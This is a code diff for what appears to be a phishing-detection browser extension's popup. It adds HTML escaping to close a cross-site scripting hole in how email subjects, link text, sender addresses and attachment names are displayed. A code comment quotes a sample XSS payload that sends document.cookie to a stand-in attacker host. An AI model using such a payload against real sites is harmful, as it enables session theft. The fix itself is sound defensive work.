@@ -11,6 +11,24 @@ const OUTCOME_LABELS = {
 const CATEGORY_LABELS = { sender: "Sender", content: "Content", links: "Links", attachments: "Attachments", platform: "Platform" };
 const CATEGORY_ICONS = { sender: "🪪", content: "📝", links: "🔗", attachments: "📎", platform: "🏳️" };
 
+// BUG FIX (round-7, security): every place below that builds HTML via a
+// template string and inserts it with .innerHTML now escapes user/attacker
+// -controlled text first. This popup previously inserted the raw email
+// subject, link anchor text, and sender address straight into innerHTML.
+// All three are attacker-controlled — an email's Subject header or a
+// link's visible text is read via .textContent (which decodes entities),
+// stored as-is, and was later re-inserted as literal HTML. A subject like
+// `Hi <img src=x onerror=fetch('https://evil.com/x?c='+document.cookie)>`
+// would execute inside this popup's page — which has chrome.storage and
+// chrome.tabs access — the moment the popup opened. escapeHtml() below
+// neutralizes the five characters that matter for breaking out of text
+// content in HTML.
+function escapeHtml(str) {
+  return String(str == null ? "" : str).replace(/[&<>"']/g, ch => (
+    { "&": "&amp;", "<": "&lt;", ">": "&gt;", '"': "&quot;", "'": "&#39;" }[ch]
+  ));
+}
+
 const contentEl = document.getElementById("content");
 const scanBtn = document.getElementById("scanBtn");
 const consentPanel = document.getElementById("consentPanel");
@@ -89,7 +107,7 @@ function renderSummaryRows(summary) {
     .map(([key, items]) => `
       <div class="pd-summary-row">
         <span class="pd-summary-label">${CATEGORY_ICONS[key] || ""} ${CATEGORY_LABELS[key] || key}</span>
-        <ul class="pd-summary-items">${items.map(i => `<li>${i.label}</li>`).join("")}</ul>
+        <ul class="pd-summary-items">${items.map(i => `<li>${escapeHtml(i.label)}</li>`).join("")}</ul>
       </div>
     `).join("");
 }
@@ -159,7 +177,7 @@ function renderAttachmentsSection(result) {
     <div class="pd-dashboard-section">
       <h2>📎 Attachments (${atts.length})</h2>
       <ul class="breakdown">
-        ${atts.slice(0, 10).map(a => `<li>${(a.name || "").replace(/[<>]/g, "")}</li>`).join("")}
+        ${atts.slice(0, 10).map(a => `<li>${escapeHtml(a.name || "")}</li>`).join("")}
       </ul>
     </div>
   `;
@@ -178,15 +196,15 @@ function renderResult(result) {
           ${result.links.slice(0, 8).map(l => {
             let host = l.href || l;
             try { host = new URL(l.href || l).hostname; } catch (e) {}
-            const textPart = l.text ? ` — anchor text: "${l.text.slice(0, 30)}"` : "";
-            return `<li><span class="pd-link-host">${host}</span>${textPart}</li>`;
+            const textPart = l.text ? ` — anchor text: "${escapeHtml(l.text.slice(0, 30))}"` : "";
+            return `<li><span class="pd-link-host">${escapeHtml(host)}</span>${textPart}</li>`;
           }).join("")}
         </ul>
       </div>`
     : "";
 
   contentEl.innerHTML = `
-    <div class="sender">${result.email}</div>
+    <div class="sender">${escapeHtml(result.email)}</div>
     <div class="pd-gauge-wrap">
       ${buildGaugeSVG(result.score)}
       <div class="pd-gauge-score" style="color:${color}">${result.score}</div>
@@ -255,8 +273,8 @@ async function renderZoneList() {
   zoneEmpty.classList.add("pd-hidden");
   zoneList.innerHTML = items.map(item => `
     <li class="pd-zone-item ${currentZone === "moderate" ? "pd-zone-item-moderate" : ""}">
-      <div class="pd-zone-item-email">${item.email}</div>
-      <div class="pd-zone-item-subject">${item.subject || "(no subject captured)"}</div>
+      <div class="pd-zone-item-email">${escapeHtml(item.email)}</div>
+      <div class="pd-zone-item-subject">${escapeHtml(item.subject) || "(no subject captured)"}</div>
       <div class="pd-zone-item-meta">
         <span>Score: ${item.score}/100</span>
         <span>${new Date(item.ts).toLocaleString()}</span>
